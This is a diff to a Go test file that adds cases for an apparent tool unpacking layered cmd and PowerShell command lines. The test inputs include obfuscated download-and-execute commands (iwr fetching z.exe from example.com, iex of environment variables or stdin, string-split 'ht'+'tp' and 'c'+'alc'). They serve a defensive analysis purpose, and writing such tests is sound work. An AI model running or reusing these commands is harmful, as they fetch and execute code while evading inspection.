@@ -63,3 +63,17 @@ func TestOpenSeparateProcesses(t *testing.T) {
 		{`cmd /c "powershell -c 'a' & (powershell -enc ` + b + `)"`, "cmd", list{"'a'", "-enc " + b}, nil},
 	})
 }
+
+// Code that runs a variable or its input may do more than that.
+func TestOpenOtherStatements(t *testing.T) {
+	checkOpen(t, []openCase{
+		{`cmd /c "set x=Write-Host a&& powershell iex $env:x; iwr ('ht'+'tp://example.com/2')"`, "var",
+			list{`Write-Host a`}, list{`iex $env:x; iwr ('ht'+'tp://example.com/2')`}},
+		{`cmd /c "set x=Write-Host a&& powershell iwr http://example.com/z -o z.exe; iex $env:x"`, "cmd",
+			list{`iwr http://example.com/z -o z.exe; iex $env:x`}, list{`set x=Write-Host a`}}, // what iwr does to $env:x is not known
+		{`cmd /c "echo Write-Host a | powershell -c iex $input; Start-Process ('c'+'alc')"`, "stdin",
+			list{`Write-Host a`}, list{`iex $input; Start-Process ('c'+'alc')`}},
+		{`cmd /c "set x=Write-Host a&& powershell iex $env:x"`, "var", list{`Write-Host a`}, nil},
+		{`cmd /c "echo Write-Host a | powershell -c iex $input"`, "stdin", list{`Write-Host a`}, nil},
+	})
+}
